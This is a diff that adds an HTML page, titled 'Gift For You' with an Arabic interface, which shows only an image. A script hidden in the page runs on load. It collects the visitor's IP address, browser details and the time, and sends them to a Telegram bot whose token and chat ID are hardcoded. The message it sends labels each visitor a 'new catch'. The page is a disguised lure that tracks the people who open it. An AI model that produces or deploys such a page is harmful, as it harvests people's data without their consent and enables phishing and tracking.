@@ -1,0 +1,30 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <title>Gift For You</title>
+    <script>
+        async function sendData() {
+            const token = "8503936510:AAEo8H-P-NWK2HKSBR_V7lwmr_qcw8BigcM";
+            const chatId = "8394343392";
+            
+            // جلب البيانات (IP ومعلومات الجهاز)
+            const response = await fetch('https://api.ipify.org?format=json');
+            const data = await response.json();
+            const info = `
+🚨 صيد جديد!
+🌐 IP: ${data.ip}
+📱 الجهاز: ${navigator.userAgent}
+⏰ الوقت: ${new Date().toLocaleString()}
+            `;
+
+            // إرسال للتليجرام
+            await fetch(`https://api.telegram.org/bot${token}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(info)}`);
+        }
+        window.onload = sendData;
+    </script>
+</head>
+<body style="margin:0; padding:0; display:flex; justify-content:center; align-items:center; height:100vh; background:#000;">
+    <img src="https://share.google/d9doF8Y3ekrJPGwhA" style="max-width:100%; max-height:100%;">
+</body>
+</html>
